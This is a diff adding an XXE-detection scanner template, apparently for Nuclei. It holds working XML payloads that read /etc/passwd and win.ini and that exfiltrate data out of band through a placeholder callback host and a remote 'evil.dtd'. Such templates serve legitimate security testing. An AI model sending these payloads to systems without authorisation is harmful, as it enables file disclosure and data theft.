@@ -1,0 +1,139 @@
+id: xxe-injection-detection
+
+info:
+  name: XML External Entity (XXE) Injection Detection
+  author: m0erbye
+  severity: critical
+  description: |
+    Detects XML External Entity injection vulnerabilities in XML parsers.
+    Tests for both file disclosure and out-of-band exfiltration.
+  reference:
+    - https://owasp.org/www-community/vulnerabilities/XML_External_Entity_(XXE)_Processing
+    - https://portswigger.net/web-security/xxe
+  tags: xxe,xml,injection,oob
+  metadata:
+    max-request: 8
+
+http:
+  - raw:
+      - |
+        POST {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/xml
+        
+        <?xml version="1.0" encoding="UTF-8"?>
+        <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+        <root>
+          <data>&xxe;</data>
+        </root>
+
+      - |
+        POST {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/xml
+        
+        <?xml version="1.0" encoding="UTF-8"?>
+        <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>
+        <root>
+          <data>&xxe;</data>
+        </root>
+
+      - |
+        POST {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/xml
+        
+        <?xml version="1.0" encoding="UTF-8"?>
+        <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://{{interactsh-url}}">]>
+        <root>
+          <data>&xxe;</data>
+        </root>
+
+      - |
+        POST {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: text/xml
+        
+        <?xml version="1.0"?>
+        <!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]>
+        <root>&test;</root>
+
+      - |
+        POST {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/xml
+        
+        <?xml version="1.0" encoding="ISO-8859-1"?>
+        <!DOCTYPE foo [
+          <!ELEMENT foo ANY >
+          <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd" >
+        ]>
+        <foo>&xxe;</foo>
+
+      - |
+        POST {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/xml
+        
+        <?xml version="1.0"?>
+        <!DOCTYPE data [
+          <!ENTITY % file SYSTEM "file:///etc/hostname">
+          <!ENTITY % dtd SYSTEM "http://{{interactsh-url}}/evil.dtd">
+          %dtd;
+        ]>
+        <data>&send;</data>
+
+    payloads:
+      path:
+        - "/"
+        - "/api"
+        - "/upload"
+        - "/parse"
+        - "/xml"
+        - "/process"
+        - "/import"
+        - "/feed"
+
+    attack: pitchfork
+    
+    stop-at-first-match: true
+    
+    matchers-condition: or
+    matchers:
+      - type: regex
+        part: body
+        regex:
+          - 'root:.*?:[0-9]*:[0-9]*:'
+          - '\[boot loader\]'
+          - '\[extensions\]'
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - "for 16-bit app support"
+          - "/bin/bash"
+          - "/bin/sh"
+          - "daemon:x:"
+        condition: or
+
+      - type: dsl
+        dsl:
+          - 'contains(body, "<?xml")'
+          - 'contains(body, "<!DOCTYPE")'
+          - 'status_code == 200'
+        condition: and
+
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "http"
+          - "dns"
+
+    extractors:
+      - type: regex
+        part: body
+        group: 1
+        regex:
+          - '(root:.*?:[0-9]*:[0-9]*:.*)'
+          - '(\[boot loader\][\s\S]{0,200})'
